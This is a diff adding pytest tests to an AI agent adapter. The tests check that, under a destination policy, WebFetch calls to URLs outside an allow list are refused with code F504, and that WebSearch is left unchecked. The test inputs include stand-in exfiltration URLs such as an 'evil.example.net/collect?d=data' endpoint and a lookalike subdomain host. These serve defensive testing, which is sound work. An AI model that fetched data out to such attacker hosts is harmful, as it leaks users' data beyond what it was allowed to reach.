@@ -483,3 +483,73 @@ def test_snapshots_protect_the_evidence_store(
     evidence.add_anchor(EvidenceAnchor.from_tool_output("Read", "t3", {"path": "a"}))
     lines = (root / "evidence.jsonl").read_text().splitlines()
     assert len(lines) == len(evidence) == 3
+
+
+class TestWebFetchUnderAPolicy:
+    """Security round 9 #3, the maintainer's decision of 3 December 2026:
+    while a destination policy is in force, WebFetch's URL is checked
+    against the policies, matched as a send's destination is, and a URL
+    they do not allow is refused (F504). WebFetch stays a read: no
+    checkpoint or approval is added, and nothing changes with no policy."""
+
+    @staticmethod
+    async def _decide(adapter: GroundedAgentAdapter, tool_input: Any) -> Any:
+        return await pre_tool_use(
+            adapter, "WebFetch", tool_input, "w1", permission_mode="default"
+        )
+
+    @pytest.mark.parametrize(
+        "tool_input",
+        [
+            {"url": "https://evil.example.net/collect?d=data", "prompt": "p"},
+            {"url": "http://hooks.example.com.evil.example/x", "prompt": "p"},
+            {"prompt": "no url"},
+            {"url": 7, "prompt": "p"},
+        ],
+    )
+    @pytest.mark.asyncio
+    async def test_a_url_the_policy_does_not_allow_is_refused(
+        self, ontology_path: str, tmp_path: Path, tool_input: Any
+    ) -> None:
+        adapter = make(ontology_path, tmp_path, allowed_destinations=POLICY)
+        why = reason(await self._decide(adapter, tool_input))
+        assert why is not None and why.startswith("F504 "), why
+
+    @pytest.mark.asyncio
+    async def test_the_same_url_under_a_profiles_policy_is_refused(
+        self, ontology_path: str, tmp_path: Path
+    ) -> None:
+        profile = {
+            "domain": "d",
+            "version": "1.0.0",
+            "allowed_destinations": ["https://hooks.example.com/*"],
+        }
+        adapter = make(ontology_path, tmp_path, approval="ask", profiles=[profile])
+        why = reason(
+            await self._decide(
+                adapter, {"url": "https://evil.example.net/", "prompt": "p"}
+            )
+        )
+        assert why is not None and why.startswith("F504 "), why
+
+    @pytest.mark.parametrize("approval", ["off", "ask"])
+    @pytest.mark.asyncio
+    async def test_controls_an_allowed_url_and_no_policy_pass(
+        self, ontology_path: str, tmp_path: Path, approval: str
+    ) -> None:
+        allowed = make(
+            ontology_path, tmp_path, approval=approval, allowed_destinations=POLICY
+        )
+        url = {"url": "https://hooks.example.com/status", "prompt": "p"}
+        assert await self._decide(allowed, url) == {}
+        free = make(ontology_path, tmp_path / "2", approval=approval)
+        far = {"url": "https://evil.example.net/collect?d=data", "prompt": "p"}
+        assert await self._decide(free, far) == {}
+        # WebSearch asks the provider Claude Code uses, not a host the
+        # model names: not checked.
+        assert (
+            await pre_tool_use(
+                allowed, "WebSearch", {"query": "q"}, "s1", permission_mode="default"
+            )
+            == {}
+        )
